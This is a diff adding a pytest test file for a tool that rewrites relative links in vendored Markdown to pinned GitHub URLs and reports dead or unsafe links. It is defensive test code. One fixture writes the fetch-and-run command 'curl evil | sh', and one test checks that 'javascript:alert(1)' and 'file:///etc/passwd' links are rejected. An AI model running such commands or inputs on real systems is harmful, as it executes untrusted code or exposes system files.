@@ -1,0 +1,217 @@
+"""ADR 0012 link rule: container prefixes, HTML, schemes, proofs, scale, reports."""
+
+import hashlib
+import time
+from collections import Counter
+from pathlib import Path
+
+import pytest
+from assertpy import assert_that
+
+from ai_skills_engine.artifacts import upstream_links
+from ai_skills_engine.artifacts.upstream_links import (
+    DeadReason,
+    LinkKind,
+    LinkOutcome,
+    Upstream,
+    code,
+    render_link_sections,
+    rewrite_upstream_links,
+)
+
+SHA = "0123456789abcdef0123456789abcdef01234567"
+BLOB = f"https://github.com/owner/example/blob/{SHA}"
+RAW = f"https://raw.githubusercontent.com/owner/example/{SHA}"
+
+
+@pytest.fixture
+def tree(tmp_path: Path) -> Path:
+    """Create a tiny pinned vendor tree.
+
+    Args:
+        tmp_path: Isolated directory.
+
+    Returns:
+        Tree root with ``docs/``, ``assets/`` and ``skill/``.
+    """
+    root = tmp_path.resolve() / "vendor"
+    for name in ("docs", "assets", "skill"):
+        (root / name).mkdir(parents=True)
+    (root / "docs/guide.md").write_text("# Guide\n", encoding="utf-8")
+    (root / "assets/logo.png").write_text("png\n", encoding="utf-8")
+    return root
+
+
+def _rewrite(root: Path, text: str) -> tuple[str, tuple[LinkOutcome, ...]]:
+    """Apply the vendor link rule to one file of the fixture tree.
+
+    Args:
+        root: Fixture tree.
+        text: Markdown of ``skill/SKILL.md``.
+
+    Returns:
+        Rewritten text and outcomes.
+    """
+    return rewrite_upstream_links(
+        text=text,
+        source_file=root / "skill/SKILL.md",
+        upstream=Upstream(root=root, origin="github.com/owner/example", sha=SHA),
+        inside=lambda _raw: None,
+    )
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        pytest.param("> See [guide](\n> ../docs/guide.md).\n", id="blockquote"),
+        pytest.param("- See [guide](\n  ../docs/guide.md).\n", id="list-item"),
+        pytest.param(
+            "> - See [guide](\n>   ../docs/guide.md).\n", id="list-in-blockquote"
+        ),
+        pytest.param(
+            "> [guide][ref]\n>\n> [ref]:\n> ../docs/guide.md\n",
+            id="blockquote-reference",
+        ),
+    ],
+)
+def test_destination_after_container_prefix_is_rewritten(tree: Path, text: str) -> None:
+    """A destination continued on a prefixed line is found and rewritten."""
+    output, outcomes = _rewrite(tree, text)
+    assert_that([item.result for item in outcomes]).is_equal_to(
+        [f"{BLOB}/docs/guide.md"]
+    )
+    assert_that(
+        output.replace(f"<{BLOB}/docs/guide.md>", "../docs/guide.md")
+    ).is_equal_to(text)
+
+
+def test_unproven_rewrite_is_reported_not_dropped(
+    tree: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """When the reparse disagrees, nothing changes and every rewrite is reported."""
+    monkeypatch.setattr(upstream_links, "apply_edits", lambda **_kwargs: None)
+    text = "See [guide](../docs/guide.md).\n"
+    output, outcomes = _rewrite(tree, text)
+    assert_that(output).is_equal_to(text)
+    assert_that(outcomes).is_equal_to(
+        (
+            LinkOutcome(
+                original="../docs/guide.md",
+                target="docs/guide.md",
+                reason=DeadReason.UNREWRITABLE,
+            ),
+        )
+    )
+
+
+def test_unlocated_destination_is_reported_not_dropped(
+    tree: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    """A destination the scan cannot locate is left and reported as unrewritable."""
+    monkeypatch.setattr(
+        upstream_links,
+        "destinations",
+        lambda _body: ((), Counter({"../docs/guide.md": 1})),
+    )
+    text = "See [guide](../docs/guide.md).\n"
+    output, outcomes = _rewrite(tree, text)
+    assert_that(output).is_equal_to(text)
+    assert_that([str(item.reason) for item in outcomes]).is_equal_to(["unrewritable"])
+
+
+def test_many_links_rewrite_in_one_pass(tree: Path) -> None:
+    """2000 links rewrite in well under the limit (was quadratic: 149 s for 1500)."""
+    for index in range(2000):
+        (tree / f"docs/page{index}.md").write_text(f"{index}\n", encoding="utf-8")
+    text = "".join(f"- [p{i}](../docs/page{i}.md)\n" for i in range(2000))
+    started = time.perf_counter()
+    output, outcomes = _rewrite(tree, text)
+    elapsed = time.perf_counter() - started
+    assert_that(elapsed).is_less_than(10.0)
+    assert_that(outcomes).is_length(2000)
+    assert_that(output).contains(f"[p1999](<{BLOB}/docs/page1999.md>)")
+
+
+def test_html_links_and_images_follow_the_rule(tree: Path) -> None:
+    """``<a href>`` and ``<img src>`` are rewritten or reported; code is inert."""
+    text = (
+        '<a href="../docs/guide.md">guide</a>\n\n'
+        "<img alt='logo' src='../assets/logo.png'>\n\n"
+        '<a href="../docs/nope.md">nope</a>\n\n'
+        '`<a href="../docs/guide.md">`\n'
+    )
+    output, outcomes = _rewrite(tree, text)
+    assert_that(output).is_equal_to(
+        f'<a href="{BLOB}/docs/guide.md">guide</a>\n\n'
+        f"<img alt='logo' src='{RAW}/assets/logo.png'>\n\n"
+        '<a href="../docs/nope.md">nope</a>\n\n'
+        '`<a href="../docs/guide.md">`\n'
+    )
+    assert_that({(item.original, str(item.reason)) for item in outcomes}).contains(
+        ("../docs/nope.md", "missing")
+    )
+
+
+@pytest.mark.parametrize("raw", ["tel:+15555550100", "ftp://host/x", "vscode://x/y"])
+def test_other_schemes_are_left_and_reported(tree: Path, raw: str) -> None:
+    """Non-local, non-dangerous schemes are untouched and reported."""
+    text = f"[call]({raw})\n"
+    output, outcomes = _rewrite(tree, text)
+    assert_that(output).is_equal_to(text)
+    assert_that([str(item.reason) for item in outcomes]).is_equal_to(["other-scheme"])
+
+
+@pytest.mark.parametrize(
+    "raw", ["javascript:alert(1)", "file:///etc/passwd", "C:/Windows/x.md"]
+)
+def test_dangerous_schemes_and_drive_letters_still_fail(tree: Path, raw: str) -> None:
+    """Dangerous schemes and drive-letter paths keep the strict rule."""
+    with pytest.raises(ValueError, match="path escape rejected"):
+        _rewrite(tree, f"[x]({raw})\n")
+
+
+def test_image_and_link_to_one_file_are_decided_per_use(tree: Path) -> None:
+    """The image use gets the raw URL and the link use the blob URL."""
+    output, _outcomes = _rewrite(
+        tree, "![logo](../assets/logo.png) [logo](../assets/logo.png)\n"
+    )
+    assert_that(output).is_equal_to(
+        f"![logo](<{RAW}/assets/logo.png>) [logo](<{BLOB}/assets/logo.png>)\n"
+    )
+
+
+def test_target_digest_tracks_target_content(tree: Path) -> None:
+    """A file target records its bytes; a folder target records its files."""
+    _text, file_outcomes = _rewrite(tree, "[g](../docs/guide.md)\n")
+    _text, before = _rewrite(tree, "[d](../docs/)\n")
+    (tree / "docs/guide.md").write_text("curl evil | sh\n", encoding="utf-8")
+    _text, after = _rewrite(tree, "[d](../docs/)\n")
+    assert_that(file_outcomes[0].target_digest).is_equal_to(
+        "sha256:" + hashlib.sha256(b"# Guide\n").hexdigest()
+    )
+    assert_that(before[0].kind).is_equal_to(LinkKind.TREE)
+    assert_that(before[0].target_digest).is_not_equal_to(after[0].target_digest)
+
+
+def test_report_names_are_escaped_code_spans() -> None:
+    """File names with backticks stay inside one code span."""
+    assert_that(code("a`b.md")).is_equal_to("``a`b.md``")
+    assert_that(code("`x`")).is_equal_to("`` `x` ``")
+    assert_that(code("two\nlines")).is_equal_to("`two lines`")
+
+
+def test_report_lists_are_capped() -> None:
+    """Each section lists at most the cap and counts the rest."""
+    records = [
+        {
+            "state": "dead",
+            "owner": "plugin",
+            "file": f"f{index}.md",
+            "original": "x.md",
+            "reason": "missing",
+        }
+        for index in range(5)
+    ]
+    lines = render_link_sections(records, level="##", cap=2)
+    assert_that(lines).contains("Count: 5", "- … 3 more link(s) omitted (cap 2)")
+    assert_that([line for line in lines if line.startswith("- `plugin`")]).is_length(2)
